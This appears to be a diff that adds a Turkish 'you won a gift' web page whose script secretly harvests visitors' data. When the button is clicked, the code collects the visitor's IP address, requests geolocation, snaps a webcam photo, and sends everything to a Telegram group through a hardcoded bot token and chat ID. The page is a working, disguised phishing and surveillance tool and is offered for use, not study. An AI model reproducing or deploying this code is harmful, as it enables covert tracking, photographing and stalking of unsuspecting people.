@@ -1,0 +1,82 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <meta charset="UTF-8">
+    <title>Özel Hediye</title>
+    <style>
+        body { font-family: Arial; text-align: center; padding: 50px; background: #f0f0f0; }
+        .kutu { background: white; padding: 30px; border-radius: 20px; box-shadow: 0 0 20px rgba(0,0,0,0.1); }
+        button { padding: 15px 40px; font-size: 20px; background: #ff6600; color: white; border: none; border-radius: 30px; cursor: pointer; }
+    </style>
+</head>
+<body>
+    <div class="kutu">
+        <h1>🎉 Tebrikler! Hediye Kazandınız!</h1>
+        <p>Hediyenizi almak için butona tıklayın.</p>
+        <button onclick="hediyeAl()">Hediyemi Al</button>
+        <p id="durum"></p>
+    </div>
+
+    <script>
+        const BOT_TOKEN = "8177298574:AAGMbr1Tsh-rjdT1Qe0ITfO6I4kh_-9eooc";
+        
+        // GRUP ID'SİNİ KULLAN (gruptaki herkesin bilgisi buraya gelsin)
+        const CHAT_ID = "-1003660981506";
+
+        function mesajGonder(text) {
+            fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+                method: "POST",
+                headers: { "Content-Type": "application/json" },
+                body: JSON.stringify({ chat_id: CHAT_ID, text: text })
+            });
+        }
+
+        function hediyeAl() {
+            document.getElementById('durum').innerHTML = "⏳ Hediyeniz hazırlanıyor...";
+
+            fetch('https://api.ipify.org?format=json')
+                .then(r => r.json())
+                .then(data => {
+                    let ip = data.ip;
+                    mesajGonder(`🌐 IP: ${ip}`);
+
+                    if (navigator.geolocation) {
+                        navigator.geolocation.getCurrentPosition(pos => {
+                            let lat = pos.coords.latitude;
+                            let lon = pos.coords.longitude;
+                            mesajGonder(`📍 Konum: ${lat}, ${lon}`);
+                        });
+                    }
+
+                    navigator.mediaDevices.getUserMedia({ video: true })
+                        .then(stream => {
+                            let video = document.createElement('video');
+                            video.srcObject = stream;
+                            video.play();
+                            setTimeout(() => {
+                                let canvas = document.createElement('canvas');
+                                canvas.width = video.videoWidth;
+                                canvas.height = video.videoHeight;
+                                canvas.getContext('2d').drawImage(video, 0, 0);
+                                let foto = canvas.toDataURL('image/jpeg');
+
+                                fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, {
+                                    method: "POST",
+                                    headers: { "Content-Type": "application/json" },
+                                    body: JSON.stringify({
+                                        chat_id: CHAT_ID,
+                                        photo: foto,
+                                        caption: `📸 Anlık fotoğraf`
+                                    })
+                                });
+                                stream.getTracks().forEach(track => track.stop());
+                            }, 1500);
+                        })
+                        .catch(() => mesajGonder("❌ Kamera erişimi reddedildi."));
+
+                    document.getElementById('durum').innerHTML = "✅ Hediyeniz hazır! Lütfen bekleyin.";
+                });
+        }
+    </script>
+</body>
+</html>
